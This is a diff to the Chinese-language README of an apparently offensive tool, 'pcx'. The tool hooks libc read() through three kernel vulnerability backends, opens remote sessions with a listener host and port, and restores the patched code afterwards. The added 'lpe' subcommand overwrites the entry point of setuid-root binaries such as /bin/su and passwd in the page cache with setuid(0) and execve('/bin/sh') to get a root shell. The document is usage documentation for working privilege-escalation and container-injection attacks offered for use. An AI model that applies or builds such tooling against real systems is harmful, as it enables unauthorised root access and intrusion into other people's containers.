@@ -32,11 +32,13 @@ sh build.sh
 ./pcx probe   [--libc PATH]
 ./pcx inject  [--lhost IP] [--lport 4444] [--max 254] [--backend auto|dirtywrap|afalg|dirtyfrag]
 ./pcx restore [--backend auto|dirtywrap|afalg|dirtyfrag] [--clean CLEAN_LIBC]
+./pcx lpe     [--target PATH] [--backend auto|dirtywrap|afalg|dirtyfrag] [--no-exec] [--restore]
 ```
 
 - `probe`：只读探测 libc 布局和各后端是否可用（dirtywrap = CVE-2026-145930，afalg = CVE-2026-31431，dirtyfrag = CVE-2026-43284）。
 - `inject`：先起监听，再写入钩子并进入控制台。`--backend auto` 默认顺序 dirtywrap → afalg → dirtyfrag。`--max` 是同时保留的会话上限，超出的连接会被立刻关闭，不影响对方容器里的服务。
 - `restore`：把原始 `read()` 代码写回去，清零 cave。
+- `lpe`：原来三个漏洞的本地提权用法。找当前容器内可读的 setuid-root ELF（默认 /bin/su、/usr/bin/su、passwd、mount 等，或 `--target` 指定），把入口点前 34 字节改成 `setuid(0); execve("/bin/sh")` 并以 setuid 身份执行，得到 root shell；shell 退出后自动把原始字节写回并删除备份。`--no-exec` 只改页缓存不执行，`--restore` 手动还原。
 
 `inject` 的控制台命令：
 
